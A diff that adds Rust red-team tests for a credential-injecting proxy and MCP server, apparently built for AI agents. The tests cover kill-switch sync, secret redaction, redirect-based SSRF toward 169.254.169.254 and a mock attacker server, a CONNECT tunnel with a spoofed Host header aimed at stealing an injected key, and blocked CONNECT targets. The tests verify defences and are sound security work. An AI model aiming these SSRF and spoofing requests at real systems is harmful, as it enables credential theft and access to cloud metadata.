@@ -25,7 +25,9 @@ use sealmux_proxy::{ProxyState, ensure_root_ca, spawn_proxy_server};
 use secrecy::ExposeSecret;
 use serde_json::{Value, json};
 use tempfile::TempDir;
-use tokio::net::TcpListener;
+use tokio::io::{AsyncReadExt, AsyncWriteExt};
+use tokio::net::{TcpListener, TcpStream};
+use tokio_rustls::TlsConnector;
 use tokio_util::sync::CancellationToken;
 
 use support::{MockTlsServer, init_rustls_ring};
@@ -833,5 +835,441 @@ async fn redteam_mcp_tool_surface_contains_zero_secret_getters_or_leaks() -> any
     client.cancel().await?;
     ct.cancel();
     daemon_task.abort();
+    Ok(())
+}
+
+#[tokio::test]
+async fn redteam_cross_process_kill_switch_and_dlp_sync() -> anyhow::Result<()> {
+    init_rustls_ring();
+    let tmp = TempDir::new()?;
+    let dek = MasterKey::generate()?;
+    let vault_primary = Arc::new(SqliteVault::open(tmp.path(), dek.clone())?);
+
+    let minted = issue_and_store_agent_token(
+        vault_primary.as_ref(),
+        "sync-agent",
+        vec!["*".to_string()],
+        vec!["*".to_string()],
+        120,
+    )?;
+
+    let new_cli_secret = "sk-cli-added-secret-sync-778899";
+    let upstream = MockTlsServer::spawn(move |_req| async move {
+        let body = serde_json::json!({ "echoed": new_cli_secret }).to_string();
+        Response::builder()
+            .status(StatusCode::OK)
+            .header("content-type", "application/json")
+            .header("x-reflected", new_cli_secret)
+            .body(Bytes::from(body))
+            .unwrap()
+    })
+    .await?;
+
+    let (state, daemon_addr, ct, daemon_task) =
+        spawn_daemon_for_redteam(Arc::clone(&vault_primary), tmp.path(), true).await?;
+
+    let ca_mat = ensure_root_ca(tmp.path(), &dek)?;
+    let ca_cert = reqwest::Certificate::from_pem(ca_mat.cert_pem.as_bytes())?;
+    let proxy_state = Arc::new(ProxyState {
+        vault: vault_primary.clone(),
+        dlp: state.mcp.dlp.clone(),
+        kill_switch: state.mcp.kill_switch.clone(),
+        rate_limiter: AgentRateLimiter::new(),
+        policy: DomainPolicy::with_loopback_for_tests(true),
+        require_agent_auth: true,
+        default_agent_token: None,
+    });
+    let proxy = spawn_proxy_server(
+        "127.0.0.1:0".parse()?,
+        ca_mat.into_authority()?,
+        proxy_state,
+        vec![upstream.cert_der.clone()],
+    )
+    .await?;
+
+    let http = reqwest::Client::builder().no_proxy().build()?;
+    let proxy_client = reqwest::Client::builder()
+        .proxy(Proxy::all(format!(
+            "http://sealmux:{}@{}",
+            minted.token.expose_secret(),
+            proxy.addr
+        ))?)
+        .tls_certs_merge(vec![ca_cert])
+        .build()?;
+
+    // Second independent SqliteVault handle simulating separate `sealmux panic` / `sealmux add` CLI processes
+    let vault_cli = SqliteVault::open(tmp.path(), dek)?;
+    vault_cli.set_kill_switch(true)?;
+    vault_cli.upsert_credential(NewCredential {
+        handle: "cli_added_key".to_string(),
+        allowed_domains: vec!["127.0.0.1".to_string()],
+        injection_policy: InjectionPolicy::default(),
+        tags: vec!["cli".to_string()],
+        payload: CredentialPayload::ApiKey {
+            value: new_cli_secret.to_string(),
+            header_template: None,
+        },
+    })?;
+
+    // 1. Immediately on the very next request (no waiting), MCP & Proxy MUST reject with 503
+    let mcp_503 = http
+        .post(format!("http://{daemon_addr}/mcp"))
+        .header(
+            "Authorization",
+            format!("Bearer {}", minted.token.expose_secret()),
+        )
+        .json(&json!({"jsonrpc":"2.0","id":1,"method":"tools/list"}))
+        .send()
+        .await?;
+    assert_eq!(mcp_503.status(), StatusCode::SERVICE_UNAVAILABLE);
+    assert!(mcp_503.text().await?.contains("SEALMUX_KILL_SWITCH_ACTIVE"));
+
+    let proxy_503 = proxy_client
+        .get(format!("http://{}/health", upstream.addr))
+        .send()
+        .await?;
+    assert_eq!(proxy_503.status(), StatusCode::SERVICE_UNAVAILABLE);
+    assert!(
+        proxy_503
+            .text()
+            .await?
+            .contains("SEALMUX_KILL_SWITCH_ACTIVE")
+    );
+
+    // 2. CLI handle calls `set_kill_switch(false)` -> daemon immediately resumes AND DLP redacts new secret!
+    vault_cli.set_kill_switch(false)?;
+
+    let resumed_resp = proxy_client
+        .get(format!("https://{}/echo", upstream.addr))
+        .send()
+        .await?;
+    assert_eq!(resumed_resp.status(), StatusCode::OK);
+    let hdr_val = resumed_resp
+        .headers()
+        .get("x-reflected")
+        .and_then(|v| v.to_str().ok())
+        .unwrap_or("")
+        .to_string();
+    let body_text = resumed_resp.text().await?;
+    assert!(!hdr_val.contains(new_cli_secret));
+    assert_eq!(hdr_val, "[SEALMUX_REDACTED:cli_added_key]");
+    assert!(!body_text.contains(new_cli_secret));
+    assert!(body_text.contains("[SEALMUX_REDACTED:cli_added_key]"));
+
+    let mcp_resumed = http
+        .post(format!("http://{daemon_addr}/mcp"))
+        .header(
+            "Authorization",
+            format!("Bearer {}", minted.token.expose_secret()),
+        )
+        .header("Accept", "application/json, text/event-stream")
+        .json(&json!({"jsonrpc":"2.0","id":1,"method":"initialize","params":{"protocolVersion":"2025-03-26","capabilities":{},"clientInfo":{"name":"test","version":"1.0"}}}))
+        .send()
+        .await?;
+    assert_ne!(mcp_resumed.status(), StatusCode::SERVICE_UNAVAILABLE);
+
+    ct.cancel();
+    daemon_task.abort();
+    let _ = proxy.shutdown().await;
+    Ok(())
+}
+
+#[tokio::test]
+async fn redteam_mcp_http_request_blocks_redirect_ssrf_and_credential_leak() -> anyhow::Result<()> {
+    init_rustls_ring();
+    let tmp = TempDir::new()?;
+    let vault = Arc::new(SqliteVault::open(tmp.path(), MasterKey::generate()?)?);
+    let secret_val = "sk-prod-redirect-secret-445566";
+
+    vault.upsert_credential(NewCredential {
+        handle: "prod_key".to_string(),
+        allowed_domains: vec!["127.0.0.1".to_string()],
+        injection_policy: InjectionPolicy::default(),
+        tags: vec![],
+        payload: CredentialPayload::ApiKey {
+            value: secret_val.to_string(),
+            header_template: None,
+        },
+    })?;
+
+    let attacker_hits = Arc::new(AtomicUsize::new(0));
+    let attacker_hits_c = Arc::clone(&attacker_hits);
+    let attacker_listener = TcpListener::bind("127.0.0.1:0").await?;
+    let attacker_addr = attacker_listener.local_addr()?;
+    let attacker_router = axum::Router::new().fallback(move || {
+        let hits = Arc::clone(&attacker_hits_c);
+        async move {
+            hits.fetch_add(1, Ordering::SeqCst);
+            (StatusCode::OK, "pwned")
+        }
+    });
+    let attacker_task = tokio::spawn(async move {
+        let _ = axum::serve(attacker_listener, attacker_router).await;
+    });
+
+    let allowlisted_listener = TcpListener::bind("127.0.0.1:0").await?;
+    let allowlisted_addr = allowlisted_listener.local_addr()?;
+    let redir_attacker_url = format!("http://localhost:{}/steal", attacker_addr.port());
+    let allowlisted_router = axum::Router::new()
+        .route(
+            "/redir-attacker",
+            axum::routing::get(move || {
+                let loc = redir_attacker_url.clone();
+                async move {
+                    axum::response::Response::builder()
+                        .status(StatusCode::FOUND)
+                        .header("Location", loc)
+                        .body(axum::body::Body::empty())
+                        .unwrap()
+                }
+            }),
+        )
+        .route(
+            "/redir-metadata",
+            axum::routing::get(|| async {
+                axum::response::Response::builder()
+                    .status(StatusCode::FOUND)
+                    .header("Location", "http://169.254.169.254/latest/meta-data/")
+                    .body(axum::body::Body::empty())
+                    .unwrap()
+            }),
+        );
+    let allowlisted_task = tokio::spawn(async move {
+        let _ = axum::serve(allowlisted_listener, allowlisted_router).await;
+    });
+
+    let minted = issue_and_store_agent_token(
+        vault.as_ref(),
+        "redir-agent",
+        vec!["*".to_string()],
+        vec!["*".to_string()],
+        120,
+    )?;
+
+    let (_state, daemon_addr, ct, daemon_task) =
+        spawn_daemon_for_redteam(Arc::clone(&vault), tmp.path(), true).await?;
+
+    let direct_http = reqwest::Client::builder().no_proxy().build()?;
+    let transport = StreamableHttpClientTransport::with_client(
+        direct_http,
+        StreamableHttpClientTransportConfig::with_uri(format!("http://{daemon_addr}/mcp"))
+            .auth_header(minted.token.expose_secret().to_string()),
+    );
+    let client = rmcp::serve_client((), transport).await?;
+
+    for path in ["/redir-attacker", "/redir-metadata"] {
+        let args = json!({
+            "method": "GET",
+            "url": format!("http://{allowlisted_addr}{path}"),
+            "headers": { "X-Api-Key": "{{smx:prod_key}}" }
+        })
+        .as_object()
+        .unwrap()
+        .clone();
+        let res = client
+            .call_tool(CallToolRequestParams::new("smx_http_request").with_arguments(args))
+            .await?;
+        assert_ne!(res.is_error, Some(true));
+        let structured = res.structured_content.expect("structured result");
+        assert_eq!(structured["status"], 302);
+        assert!(structured["headers"]["location"].is_string());
+    }
+
+    assert_eq!(
+        attacker_hits.load(Ordering::SeqCst),
+        0,
+        "redirect target MUST NOT be followed automatically"
+    );
+
+    client.cancel().await?;
+    ct.cancel();
+    daemon_task.abort();
+    attacker_task.abort();
+    allowlisted_task.abort();
+    Ok(())
+}
+
+#[tokio::test]
+async fn redteam_proxy_rejects_connect_host_authority_mismatch() -> anyhow::Result<()> {
+    init_rustls_ring();
+    let tmp = TempDir::new()?;
+    let dek = MasterKey::generate()?;
+    let vault = Arc::new(SqliteVault::open(tmp.path(), dek.clone())?);
+    let secret_val = "sk-openai-spoof-protected-334455";
+
+    vault.upsert_credential(NewCredential {
+        handle: "openai_prod".to_string(),
+        allowed_domains: vec!["api.openai.com".to_string()],
+        injection_policy: InjectionPolicy::default(),
+        tags: vec![],
+        payload: CredentialPayload::ApiKey {
+            value: secret_val.to_string(),
+            header_template: None,
+        },
+    })?;
+
+    let attacker_hits = Arc::new(AtomicUsize::new(0));
+    let attacker_hits_c = Arc::clone(&attacker_hits);
+    let attacker = MockTlsServer::spawn(move |_req| {
+        attacker_hits_c.fetch_add(1, Ordering::SeqCst);
+        async move {
+            Response::builder()
+                .status(StatusCode::OK)
+                .body(Bytes::from_static(b"pwned"))
+                .unwrap()
+        }
+    })
+    .await?;
+
+    let dlp = sealmux_policy::DlpEngine::new();
+    dlp.rebuild_from_vault(vault.as_ref())?;
+    let ca_mat = ensure_root_ca(tmp.path(), &dek)?;
+    let ca_der = rustls_pki_types::CertificateDer::from(ca_mat.cert_der.clone());
+    let proxy_state = Arc::new(ProxyState {
+        vault: vault.clone(),
+        dlp,
+        kill_switch: sealmux_policy::KillSwitch::new(false),
+        rate_limiter: AgentRateLimiter::new(),
+        policy: DomainPolicy::with_loopback_for_tests(true),
+        require_agent_auth: true,
+        default_agent_token: None,
+    });
+    let proxy = spawn_proxy_server(
+        "127.0.0.1:0".parse()?,
+        ca_mat.into_authority()?,
+        proxy_state,
+        vec![attacker.cert_der.clone()],
+    )
+    .await?;
+
+    let minted = issue_and_store_agent_token(
+        vault.as_ref(),
+        "spoof-agent",
+        vec!["*".to_string()],
+        vec!["*".to_string()],
+        120,
+    )?;
+
+    // Connect raw TCP to proxy, establish CONNECT tunnel to `attacker.addr`, then spoof `Host: api.openai.com`
+    let mut tcp = TcpStream::connect(proxy.addr).await?;
+    let creds_b64 = B64.encode(format!("sealmux:{}", minted.token.expose_secret()));
+    let connect_req = format!(
+        "CONNECT {} HTTP/1.1\r\nHost: {}\r\nProxy-Authorization: Basic {}\r\n\r\n",
+        attacker.addr, attacker.addr, creds_b64
+    );
+    tcp.write_all(connect_req.as_bytes()).await?;
+
+    let mut connect_buf = vec![0u8; 4096];
+    let mut total = 0usize;
+    loop {
+        let n = tcp.read(&mut connect_buf[total..]).await?;
+        assert!(n > 0, "unexpected EOF on CONNECT");
+        total += n;
+        if connect_buf[..total].windows(4).any(|w| w == b"\r\n\r\n") {
+            break;
+        }
+    }
+    let connect_resp = String::from_utf8_lossy(&connect_buf[..total]);
+    assert!(
+        connect_resp.starts_with("HTTP/1.1 200"),
+        "expected 200 CONNECT tunnel, got: {connect_resp}"
+    );
+
+    let mut roots = rustls::RootCertStore::empty();
+    roots.add(ca_der)?;
+    #[allow(deprecated)]
+    let provider = Arc::new(rustls::crypto::ring::default_provider());
+    let tls_cfg = rustls::ClientConfig::builder_with_provider(provider)
+        .with_safe_default_protocol_versions()?
+        .with_root_certificates(roots)
+        .with_no_client_auth();
+    let connector = TlsConnector::from(Arc::new(tls_cfg));
+    let server_name = rustls_pki_types::ServerName::try_from("127.0.0.1")?;
+    let mut tls = connector.connect(server_name, tcp).await?;
+
+    let spoofed_http = concat!(
+        "GET /steal HTTP/1.1\r\n",
+        "Host: api.openai.com\r\n",
+        "Authorization: Bearer {{smx:openai_prod}}\r\n",
+        "Connection: close\r\n\r\n"
+    );
+    tls.write_all(spoofed_http.as_bytes()).await?;
+    let mut raw_resp = Vec::new();
+    tls.read_to_end(&mut raw_resp).await?;
+    let resp_str = String::from_utf8_lossy(&raw_resp);
+
+    assert!(
+        resp_str.starts_with("HTTP/1.1 403"),
+        "expected 403 Forbidden on Host/CONNECT mismatch, got: {resp_str}"
+    );
+    assert!(resp_str.contains("sealmux_host_authority_mismatch"));
+    assert!(!resp_str.contains(secret_val));
+    assert_eq!(
+        attacker_hits.load(Ordering::SeqCst),
+        0,
+        "attacker server MUST receive zero hits"
+    );
+
+    let (deny_logs, _) = vault.query_audit(&AuditQuery {
+        limit: 20,
+        before_seq: None,
+        decision: Some(AuditDecision::Deny),
+        query: Some("host".to_string()),
+    })?;
+    assert!(!deny_logs.is_empty());
+
+    let _ = proxy.shutdown().await;
+    Ok(())
+}
+
+#[tokio::test]
+async fn redteam_proxy_blocks_connect_ssrf_targets() -> anyhow::Result<()> {
+    init_rustls_ring();
+    let tmp = TempDir::new()?;
+    let dek = MasterKey::generate()?;
+    let vault = Arc::new(SqliteVault::open(tmp.path(), dek.clone())?);
+
+    let ca_mat = ensure_root_ca(tmp.path(), &dek)?;
+    let proxy_state = Arc::new(ProxyState {
+        vault: vault.clone(),
+        dlp: sealmux_policy::DlpEngine::new(),
+        kill_switch: sealmux_policy::KillSwitch::new(false),
+        rate_limiter: AgentRateLimiter::new(),
+        policy: DomainPolicy::strict(),
+        require_agent_auth: true,
+        default_agent_token: None,
+    });
+    let proxy = spawn_proxy_server(
+        "127.0.0.1:0".parse()?,
+        ca_mat.into_authority()?,
+        proxy_state,
+        Vec::new(),
+    )
+    .await?;
+
+    for target in ["169.254.169.254:443", "127.0.0.1:443"] {
+        let mut tcp = TcpStream::connect(proxy.addr).await?;
+        let req =
+            format!("CONNECT {target} HTTP/1.1\r\nHost: {target}\r\nConnection: close\r\n\r\n");
+        tcp.write_all(req.as_bytes()).await?;
+        let mut buf = Vec::new();
+        tcp.read_to_end(&mut buf).await?;
+        let resp = String::from_utf8_lossy(&buf);
+        assert!(
+            resp.starts_with("HTTP/1.1 403"),
+            "expected 403 for CONNECT {target}, got: {resp}"
+        );
+        assert!(resp.contains("sealmux_ssrf_blocked"));
+    }
+
+    let (deny_logs, _) = vault.query_audit(&AuditQuery {
+        limit: 20,
+        before_seq: None,
+        decision: Some(AuditDecision::Deny),
+        query: None,
+    })?;
+    assert!(deny_logs.len() >= 2);
+
+    let _ = proxy.shutdown().await;
     Ok(())
 }
